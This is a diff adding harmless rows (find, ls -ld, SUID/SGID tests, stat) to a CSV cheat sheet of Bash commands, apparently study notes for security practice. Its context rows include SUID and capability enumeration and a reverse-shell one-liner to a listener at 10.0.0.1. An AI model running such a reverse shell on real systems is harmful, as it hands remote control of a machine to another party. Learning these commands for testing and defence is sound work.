@@ -84,6 +84,7 @@ find,-perm -2000,Finds files with the SGID permission,find / -perm -2000 2>/dev/
 find,-name,Searches for files by exact name or with wildcards,find -name '*xampl*.sh'
 find,-user,Filters by owning user,find /home -user john
 find,-writable,Shows only files you have write permission on,find /etc -writable 2>/dev/null
+find,.,"Lists every file and folder in the current directory, including subdirectories",find .
 getcap,-r,Searches for and shows capabilities recursively through subfolders,getcap -r / 2>/dev/null
 /dev/tcp/$ip/$port,/dev/udp/$ip/$port,"Same pseudo-device for UDP; both only work in Bash, not in zsh",echo '' > /dev/udp/192.168.100.1/53
 /dev/tcp/$ip/$port,bash -i >& ... 0>&1,Reverse shell one-liner: sends an interactive bash to a listener,bash -i >& /dev/tcp/10.0.0.1/443 0>&1
@@ -97,6 +98,7 @@ which,/usr/bin/bash /bin/bash /usr/bin/zsh /bin/zsh,Typical paths where the shel
 which,tool &>/dev/null,Checks quietly whether a tool is installed (exit code 0 if found),"which nmap &>/dev/null && echo ""installed"""
 ls,-l /usr/bin/sh,"On a link, shows where it points (sh → dash or bash)",ls -l /usr/bin/sh
 ls,-l,"Detailed listing (permissions, owner, size, date)",ls -l /etc
+ls,-ld,"Shows the directory's own details (permissions, owner) instead of listing its content",ls -ld /etc/ssh
 sudo,pacman -S,Arch Linux: installs a package,sudo pacman -S dash
 sudo,su,Switches to the root session permanently until you exit,sudo su
 ln,-sf,Creates a symbolic link and replaces it if it already exists,sudo ln -sf /usr/bin/dash /usr/bin/sh
@@ -307,6 +309,8 @@ ssh-keygen,-f,Sets the path/name of the key files,ssh-keygen -f ~/.ssh/my_key
 [[ ]],"*""text""*",Quoted part of a pattern is taken literally (it can hold spaces),"[[ ""$line"" == *""Failed password""* ]]"
 [[ ]],-v,True if the variable or array key exists (is set),"[[ -v attempts[$ip] ]] && echo ""seen before"""
 [[ ]],! -v,True if the variable or array key does NOT exist yet,[[ ! -v attempts[$ip] ]] && attempts[$ip]=0
+[[ ]],-u,True if the file has the SUID bit,"[[ -u /usr/bin/passwd ]] && echo ""SUID"""
+[[ ]],-g,True if the file has the SGID bit,"[[ -g ""$file"" ]] && echo ""SGID"""
 function name(){ commands },local,Creates a variable that only exists inside the function,"local file=""$1"""
 function name(){ commands },name() { ...; },The function keyword is optional; call it just by its name,my_function() { echo hi; }; my_function
 function name(){ commands },function name { },Other syntax: with the function keyword the () are optional,"function check { echo ""$1""; }"
@@ -370,3 +374,5 @@ local,-i,Local integer variable: its value is treated as a number,local -i count
 local,-r,Local read-only variable: it can't be changed inside the function,"local -r hash=""$1"""
 local,-a,Local indexed array,local -a ports=(22 80 443)
 local,-A,Local associative array (key=value),local -A users=([root]=0)
+stat,-c%s,Prints only the size in bytes,stat -c%s file.txt
+stat,-c%U,Prints only the owner's user name,stat -c%U /etc/shadow
